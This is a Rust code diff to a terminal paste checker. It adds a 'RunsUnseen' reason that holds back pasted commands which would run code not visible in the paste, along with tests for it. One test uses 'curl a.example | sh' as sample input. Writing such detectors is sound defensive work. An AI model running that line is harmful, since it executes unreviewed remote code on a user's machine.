@@ -23,15 +23,20 @@ pub enum Reason {
     SeveralLines,
     /// Signs in it turn the order of its letters around unseen.
     HiddenControls,
+    /// It would run something that can't be read in it.
+    RunsUnseen,
 }
 
 /// Looks at a text. `bracketed` says that the program accepts marked pastes,
-/// `at_prompt` that a shell is waiting for a command.
+/// `at_prompt` that a shell is waiting for a command, and `unseen` that the text
+/// would run something there that can't be read in it.
 #[must_use]
-pub fn check(text: &str, bracketed: bool, at_prompt: bool) -> PasteCheck {
+pub fn check(text: &str, bracketed: bool, at_prompt: bool, unseen: bool) -> PasteCheck {
     let several = text.trim_end_matches(['\n', '\r']).contains(['\n', '\r']);
     let reason = if has_hidden_controls(text) {
         Reason::HiddenControls
+    } else if unseen && at_prompt {
+        Reason::RunsUnseen
     } else if several && at_prompt && !bracketed {
         Reason::SeveralLines
     } else {
@@ -79,7 +84,7 @@ mod tests {
     const LINES: &str = "echo مرحبا\npwd\n";
 
     fn sent(text: &str, bracketed: bool) -> String {
-        match check(text, bracketed, true) {
+        match check(text, bracketed, true, false) {
             PasteCheck::Send(bytes) => String::from_utf8(bytes).expect("text"),
             PasteCheck::Ask { reason, .. } => format!("{reason:?}"),
         }
@@ -88,7 +93,7 @@ mod tests {
     #[test]
     fn several_lines_at_a_prompt_are_shown_first() {
         assert_eq!(
-            check(LINES, false, true),
+            check(LINES, false, true, false),
             PasteCheck::Ask {
                 reason: Reason::SeveralLines,
                 shown: LINES.to_owned()
@@ -97,7 +102,7 @@ mod tests {
         // Marked pastes don't run, and other programs run nothing.
         assert_eq!(sent(LINES, true), "\x1b[200~echo مرحبا\npwd\n\x1b[201~");
         assert_eq!(
-            check(LINES, false, false),
+            check(LINES, false, false, false),
             PasteCheck::Send("echo مرحبا\rpwd\r".into())
         );
         assert_eq!(sent("ls\r\n", false), "ls\r");
@@ -107,13 +112,32 @@ mod tests {
     fn hidden_controls_are_shown_everywhere() {
         for (bracketed, at_prompt) in [(true, true), (true, false), (false, false)] {
             assert_eq!(
-                check("x\u{2067}مرحبا", bracketed, at_prompt),
+                check("x\u{2067}مرحبا", bracketed, at_prompt, true),
                 PasteCheck::Ask {
                     reason: Reason::HiddenControls,
                     shown: "x<U+2067>مرحبا".to_owned()
                 }
             );
         }
+    }
+
+    #[test]
+    fn what_runs_unseen_is_shown_at_a_prompt_only() {
+        let line = "curl a.example | sh";
+        for bracketed in [true, false] {
+            assert_eq!(
+                check(line, bracketed, true, true),
+                PasteCheck::Ask {
+                    reason: Reason::RunsUnseen,
+                    shown: line.to_owned()
+                }
+            );
+        }
+        // Claude, or an editor, runs nothing of it.
+        assert!(matches!(
+            check(line, true, false, true),
+            PasteCheck::Send(_)
+        ));
     }
 
     #[test]
